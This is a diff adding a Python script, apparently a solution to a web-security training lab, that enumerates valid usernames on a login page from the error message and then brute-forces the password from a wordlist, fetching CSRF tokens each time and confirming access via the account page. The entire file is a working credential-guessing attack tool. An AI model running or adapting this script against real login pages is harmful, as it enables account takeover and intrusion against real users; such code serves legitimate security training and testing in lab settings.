@@ -1,1 +1,72 @@
+import re
+import requests
 
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+login_url = f"{base_url}/login"
+
+USERNAMES_FILE = "usernames.txt"
+PASSWORDS_FILE = "passwords.txt"
+
+
+def load_list(path):
+    with open(path, encoding="utf-8") as f:
+        return [line.strip() for line in f if line.strip()]
+
+
+def get_csrf(html):
+    match = re.search(r'name="csrf"[^>]*value="([^"]+)"', html) or \
+            re.search(r'value="([^"]+)"[^>]*name="csrf"', html)
+    return match.group(1) if match else None
+
+
+def try_login(username, password):
+    """Log in with a fresh session. Returns (session, response)."""
+    session = requests.Session()
+    page = session.get(login_url, timeout=10)
+    data = {'username': username, 'password': password}
+    token = get_csrf(page.text)
+    if token:
+        data['csrf'] = token
+    response = session.post(login_url, data=data, allow_redirects=False, timeout=10)
+    return session, response
+
+
+usernames = load_list(USERNAMES_FILE)
+print(f"[*] Testing {len(usernames)} usernames...")
+
+valid_user = None
+for user in usernames:
+    _, r = try_login(user, "invalid-password")
+    if "Invalid username" not in r.text:
+        valid_user = user
+        print(f"[*] Valid username found: {user}")
+        break
+
+if valid_user is None:
+    print("[*] No valid username found. Check the wordlist and the login response.")
+    exit(1)
+
+
+passwords = load_list(PASSWORDS_FILE)
+print(f"[*] Testing {len(passwords)} passwords for {valid_user}...")
+
+found_password = None
+for pwd in passwords:
+    session, r = try_login(valid_user, pwd)
+    if r.status_code == 302:
+        found_password = pwd
+        print(f"[*] Password found: {pwd}")
+        break
+
+if found_password is None:
+    print("[*] No password matched. Check the wordlist and the login response.")
+    exit(1)
+
+
+account = session.get(f"{base_url}/my-account", timeout=10)
+if valid_user in account.text:
+    print(f"[*] Account page for {valid_user} loaded.")
+else:
+    print(f"[*] Account page did not show {valid_user}. Status: {account.status_code}")
+
+print("[*] Check the lab banner to confirm it is solved.")
